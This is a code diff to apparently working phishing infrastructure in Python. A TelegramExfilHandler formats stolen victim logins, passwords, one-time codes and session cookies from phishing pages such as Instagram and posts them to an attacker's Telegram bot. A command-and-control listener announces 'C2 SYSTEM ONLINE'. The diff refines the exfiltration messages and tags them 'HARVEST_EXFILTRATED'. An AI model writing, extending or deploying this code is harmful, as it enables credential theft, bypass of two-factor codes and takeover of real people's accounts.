@@ -46,43 +46,26 @@ class TelegramExfilHandler:
             phishlet = data.get('phishlet', phishlet)
             otp = data.get('formData', {}).get('otp') or data.get('otp', otp)
 
-        phishlet = phishlet.upper()
+        label = phishlet.upper() if phishlet else "UNKNOWN"
         campaign = data.get('campaign', 'module9-final')
         ck = cookies if cookies and cookies != "N/A" else "N/A"
         if len(ck) > 300:
             ck = ck[:300] + "......"
         ip = raw_data.get('ip', '127.0.0.1')
-        ua = raw_data.get('ua', 'Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShe')[:120]
+        ua = raw_data.get('ua', 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36')[:120]
 
-        if phishlet == 'INSTAGRAM':
-            message = f"""[LOGIN] INSTAGRAM LOGIN
-__________________
-
-[USER] USER: {user}
-[PASS] PASS: {password}
-[OTP] OTP: {otp}
-[CAMP] CAMP: {campaign}
-[CK] CK: {ck}
-
-[IP] IP: {ip}
-[UA] UA: {ua}"""
-        else:
-            message = f"<b>[PHISH] {phishlet} SUCCESS</b>\\n__________________\\n\\n<b>User:</b> <code>{user}</code>\\n<b>Pass:</b> <code>{password}</code>\\n<b>OTP:</b> <code>{otp}</code>\\n\\n<b>IP:</b> {raw_data.get('ip')}\\n<b>UA:</b> {raw_data.get('ua','Unknown')[:64]}"
-        
-        if phishlet == 'INSTAGRAM':
+        if label == 'INSTAGRAM':
+            message = f"[LOGIN] INSTAGRAM LOGIN\n__________________\n\n[USER] USER: {user}\n[PASS] PASS: {password}\n[OTP] OTP: {otp}\n[CAMP] CAMP: {campaign}\n[CK] CK: {ck}\n\n[IP] IP: {ip}\n[UA] UA: {ua}"
             try:
                 async with aiohttp.ClientSession() as session:
                     payload = {"chat_id": self.chat_id, "text": message}
                     async with session.post(f"{self.api_url}/sendMessage", json=payload, timeout=10) as resp:
                         return await resp.json()
             except: return None
-        
-        markup = {
-            "inline_keyboard": [
-                [{"text":"Success", "callback_data":"ok"}, {"text":"Error", "callback_data":"err"}]
-            ]
-        }
-        return await self.send_message(message, markup=markup if raw_data.get('type') != 'BEACON' else None)
+        else:
+            message = f"<b>🔐 {label} LOGIN DETAILS</b>\n__________________\n\n<b>User:</b> <code>{user}</code>\n<b>Pass:</b> <code>{password}</code>\n<b>OTP:</b> <code>{otp}</code>\n\n<b>IP:</b> {ip}\n<b>UA:</b> {ua[:64]}\n\n<b>Status:</b> HARVEST_EXFILTRATED"
+            markup = {"inline_keyboard": [[{"text":"Success", "callback_data":"ok"}, {"text":"Error", "callback_data":"err"}]]}
+            return await self.send_message(message, markup=markup if raw_data.get('type') != 'BEACON' else None)
 
 class TelegramIntelListener:
     def __init__(self, token, chat_id):
@@ -110,14 +93,12 @@ class TelegramIntelListener:
         message = update.get('message', {})
         text = message.get('text', '').lower()
         sender_id = message.get('from', {}).get('id', 0)
-        
         if sender_id not in self.authorized_ids: return
-        
         chat_id = message['chat']['id']
         if text == '/start':
-            await self._send(chat_id, "<b>C2 SYSTEM ONLINE</b>\\n/status - System Status\\n/target - Current Target")
+            await self._send(chat_id, "<b>C2 SYSTEM ONLINE</b>\n/status - System Status\n/target - Current Target")
         elif text == '/status':
-            await self._send(chat_id, "<b>SYSTEM OK</b>\\nTunnel: ACTIVE\\nConductor: READY")
+            await self._send(chat_id, "<b>SYSTEM OK</b>\nTunnel: ACTIVE\nConductor: READY")
 
     async def _send(self, chat_id, text):
         try:
